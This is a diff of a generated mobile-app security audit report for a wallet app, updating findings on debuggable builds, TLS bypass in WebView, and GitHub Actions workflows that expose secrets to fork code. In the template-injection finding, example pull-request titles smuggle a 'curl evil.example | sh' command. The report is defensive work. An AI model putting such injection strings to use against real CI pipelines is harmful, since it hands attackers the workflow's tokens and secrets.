@@ -1,7 +1,7 @@
 # Security audit: acme-wallet
 
 - **Date:** 2026-01-01
-- **Scanner:** masaudit 0.12.1, rules 2.8.0
+- **Scanner:** masaudit 0.13.0, rules 2.9.0
 - **Platforms:** Android, iOS, CI/CD pipeline
 - **App profile:** banking (Banking, payments, wallets, crypto, loans, or insurance); MAS-L1+L2+R+P; from --app-type
 - **Code clues (suggestions only, not applied):**
@@ -13,7 +13,7 @@
 
 1. **Release build is debuggable** (critical, minutes) at `android/app/build.gradle.kts:17`
 2. **WebView ignores TLS certificate errors** (critical, minutes) at `android/app/src/main/java/com/acme/wallet/WalletApi.kt:40`
-3. **pull\_request\_target workflow checks out the pull request's code** (critical, hours) at `.github/workflows/release.yml:10`
+3. **Workflow with secrets checks out the pull request's code** (critical, hours) at `.github/workflows/release.yml:10`
 
 ## Fix before release
 
@@ -85,7 +85,7 @@ override fun onReceivedSslError(
 
 **Effort:** minutes · **IDs:** MASWE-0027 · MASVS-NETWORK-1 · MASTG-TEST-0284 · **Book:** [§16.4](https://github.com/hossam9k/mobile-app-security/blob/main/book/07-platform-surfaces-and-new-frontiers.md#164-loading-untrusted-content)
 
-### 3. pull\_request\_target workflow checks out the pull request's code
+### 3. Workflow with secrets checks out the pull request's code
 
 - **Rule:** `CI-003` · **Severity:** critical · **Confidence:** High confidence
 - **Where:** `.github/workflows/release.yml:10`
@@ -97,9 +97,9 @@ Matched line (masked):
 ref: ${{ github.event.pull_request.head.sha }}
 ```
 
-**Why it matters:** `pull_request_target` runs with your secrets and a write token even for pull requests from forks. Checking out and building the fork's code hands both to whoever opened the pull request, as happened to Ultralytics, Nx, and TanStack. A job that keeps forks out is reported as high, or medium when no later step runs the checked-out code.
+**Why it matters:** `pull_request_target`, `workflow_run`, and `issue_comment` run with your secrets and can get a write token, even when the code comes from a fork. Building that code hands both to whoever opened the pull request, as happened to Ultralytics, Nx, and TanStack. A job that keeps outsiders out is reported lower.
 
-**Fix:** Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
+**Fix:** Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, `workflow_run`, or `issue_comment`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
 
 ```yaml
 on:
@@ -118,7 +118,7 @@ jobs:
       - run: ./gradlew assembleDebug
 ```
 
-**How to verify:** Search the workflow for `pull_request_target` and confirm no job in it checks out `github.event.pull_request.head.*` or runs `gh pr checkout`.
+**How to verify:** Search the workflows for `pull_request_target`, `workflow_run`, and `issue_comment`. Confirm no job in them checks out `github.event.pull_request.head.*`, `github.event.workflow_run.head_sha`, or `refs/pull/`, or runs `gh pr checkout`.
 
 **Effort:** hours · **IDs:** none · **Book:** [§15.3](https://github.com/hossam9k/mobile-app-security/blob/main/book/06-the-build-and-release-pipeline.md#153-hardening-the-workflow)
 
@@ -189,7 +189,7 @@ Matched line (masked):
 ### 6. Untrusted event text is pasted into a run script
 
 - **Rule:** `CI-004` · **Severity:** high · **Confidence:** High confidence
-- **Where:** `.github/workflows/release.yml:11`
+- **Where:** `.github/workflows/release.yml:12`
   - \`github.event.pull\_request.title\` is pasted into the script before it runs: text an outsider controls can become shell commands.
 
 Matched line (masked):
@@ -200,7 +200,7 @@ Matched line (masked):
 
 **Why it matters:** GitHub replaces `${{ }}` before the shell runs, so a pull request title, issue body, or branch name becomes part of your script. A title such as `x"; curl evil | sh` then runs as your workflow, with its token and secrets. Free-text dispatch inputs, which only writers can set, are reported as medium.
 
-**Fix:** Pass the value through `env:` and read it as a quoted shell variable, so it stays data.
+**Fix:** Pass the value through `env:` and read it as a quoted shell variable, so it stays data. In `actions/github-script`, read it from `context.payload` or `process.env`.
 
 ```yaml
 # Wrong: a PR titled   x"; curl -s https://evil.example | sh; echo "   runs as your script
@@ -212,7 +212,7 @@ Matched line (masked):
   run: echo "Checking $PR_TITLE"
 ```
 
-**How to verify:** Run zizmor (`template-injection` audit) or actionlint; no `run:` block should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
+**How to verify:** Run zizmor (`template-injection` audit) or actionlint; no `run:` block or github-script `script:` should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
 
 **Effort:** minutes · **IDs:** none · **Book:** [§15.3](https://github.com/hossam9k/mobile-app-security/blob/main/book/06-the-build-and-release-pipeline.md#153-hardening-the-workflow)
 
@@ -912,12 +912,15 @@ These checks ran and found nothing to fix.
 - Keystore key stays unlocked long after authentication (`AND-074`)
 - WebView opens any URL with no allowlist (`AND-075`)
 - Sensitive field lets the keyboard learn what is typed (`AND-076`)
+- Release build is signed with the debug key (`AND-077`)
+- Content provider opens any file the caller names (`AND-078`)
+- App starts any Intent a link or another app describes (`AND-079`)
 
 **iOS**
 
 - An ATS exception allows plain HTTP to a host (`IOS-002`)
 - A TLS version below 1.2 is allowed (`IOS-003`)
-- A server-trust handler accepts certificates without validating them (`IOS-004`)
+- The app accepts server certificates without validating them (`IOS-004`)
 - Pinning code falls back to default handling when no pin matches (`IOS-005`)
 - Pinned domain has no backup pin (`IOS-006`)
 - Keychain item can migrate to another device (`IOS-009`)
@@ -952,6 +955,7 @@ These checks ran and found nothing to fix.
 - Password field rendered inside a web view (`IOS-045`)
 - Secret file is written where backups copy it (`IOS-046`)
 - A host the app calls isn't in NSPinnedDomains (`IOS-047`)
+- Web view host check accepts look-alike domains (`IOS-048`)
 
 **Cross-platform code**
 
@@ -999,6 +1003,11 @@ These checks ran and found nothing to fix.
 - Hidden bidirectional character can make code read differently from how it runs (`XPL-049`)
 - Card security code, magnetic-stripe data, or PIN block is saved on the device (`XPL-050`)
 - Full card number is saved on the device without encryption (`XPL-051`)
+- Firebase rules open the whole database or file store (`XPL-052`)
+- SQL query built by joining strings (Swift, Objective-C, Dart) (`XPL-053`)
+- Web page gets the camera, microphone, or location without a check (`XPL-054`)
+- Build downloads dependencies over plain HTTP (`XPL-055`)
+- Session replay records the screen without masking (`XPL-056`)
 
 **CI/CD pipeline**
 
@@ -1051,11 +1060,11 @@ isDebuggable = true
 handler.proceed()
 ```
 
-### Task 3: pull\_request\_target workflow checks out the pull request's code (CI-003, critical)
+### Task 3: Workflow with secrets checks out the pull request's code (CI-003, critical)
 
 - File: `.github/workflows/release.yml:10`
-- Change: Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
-- Verify: Search the workflow for `pull_request_target` and confirm no job in it checks out `github.event.pull_request.head.*` or runs `gh pr checkout`.
+- Change: Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, `workflow_run`, or `issue_comment`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
+- Verify: Search the workflows for `pull_request_target`, `workflow_run`, and `issue_comment`. Confirm no job in them checks out `github.event.pull_request.head.*`, `github.event.workflow_run.head_sha`, or `refs/pull/`, or runs `gh pr checkout`.
 - Current code (data, masked):
 
 ```text
@@ -1086,9 +1095,9 @@ ref: ${{ github.event.pull_request.head.sha }}
 
 ### Task 6: Untrusted event text is pasted into a run script (CI-004, high)
 
-- File: `.github/workflows/release.yml:11`
-- Change: Pass the value through `env:` and read it as a quoted shell variable, so it stays data.
-- Verify: Run zizmor (`template-injection` audit) or actionlint; no `run:` block should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
+- File: `.github/workflows/release.yml:12`
+- Change: Pass the value through `env:` and read it as a quoted shell variable, so it stays data. In `actions/github-script`, read it from `context.payload` or `process.env`.
+- Verify: Run zizmor (`template-injection` audit) or actionlint; no `run:` block or github-script `script:` should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
 - Current code (data, masked):
 
 ```text
@@ -1309,4 +1318,4 @@ minSdk = 23
 
 ---
 
-Generated by masaudit v0.12.1 — https://github.com/hossam9k/masaudit
+Generated by masaudit v0.13.0 — https://github.com/hossam9k/masaudit
